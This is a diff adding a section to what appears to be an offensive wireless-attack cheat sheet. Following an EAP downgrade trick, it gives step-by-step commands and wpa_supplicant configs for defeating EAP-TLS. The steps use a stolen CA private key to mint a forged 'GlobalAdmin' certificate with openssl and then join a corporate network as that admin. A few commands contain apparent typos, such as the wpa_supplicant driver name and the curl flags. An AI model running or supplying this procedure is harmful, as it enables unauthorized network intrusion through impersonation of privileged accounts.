@@ -88,3 +88,80 @@ Then,
     sudo /usr/bin/hostapd /tmp/downgrade/mana.conf
 
 Enjoy your cleartext password!
+
+## Defeat EAP-TLS by stealing its CA private key
+
+### 1) Connect to the network (needs credentials)
+
+corpnet.conf
+
+    network={
+        ssid="CorpNet"
+        scan_ssid=1
+        key_mgmt=WPA-EAP
+        identity="DOMAIN\user.name"
+        password="Password1234"
+        eap=PEAP
+        phase1="peapver=1"
+        phase2="auth=MSCHAPV2"
+    }
+
+Then,
+
+    sudo wpa_supplicant -Dn180211 -i wlan1 -c corpnet.conf -B
+    sudo dhclient wlan1
+
+### 2) Steal the CA cert and key (depends on use case scenario)
+
+Scenarios can be:
+
+- Directory indexing on a web server
+
+- Leaked on a GitHub/GitLab repository
+
+- Breached CA key on the dark web
+
+- etc.
+
+### 3) Mint a certificate
+
+Create a new key
+
+    openssl req -newkey rsa:2048 -nodes -keyout attacker.key -out attacker.csr -subj '/C=ES/O=CONTOSO/CN=GLOBAL\\GlobalAdmin'
+
+Sign a request
+
+    openssl x509 -req -in attacker.csr -CA ca.crt -CAkey ca.key -CAcreateserial -out attacker.crt -days 365
+
+Verify against authority
+
+    openssl verify -CAfile ca.crt attacker.crt
+
+### 4) Authenticate with the forged certificate
+
+Write a secure.conf file containing the forged certificates and key
+
+    network={
+        ssid="CorpNet-Secure"
+        scan_ssid=1
+        key_mgmt=WPA-EAP
+        eap=TLS
+        identity="GLOBAL\GlobalAdmin"
+        ca_cert="/home/user/ca/ca.crt"
+        client_cert="/home/user/ca/attacker.crt"
+        private_key="/home/user/ca/attacker.key"
+    }
+
+Release the radio before bringing the new profile
+
+    sudo pkill -f 'wpa_supplicant.*wlan1'
+
+Reinitialize with the new profile
+
+    sudo wpa_supplicant -Dn180211 -i wlan1 -c secure.conf -B
+    sudo iw dev wlan1 link
+    sudo dhclient -v wlan1
+
+### 5) Authenticate and GG
+
+    curl -s -L /tmp/cookie.txt -b /tmp/cookie.txt http://192.168.8.1/login.php
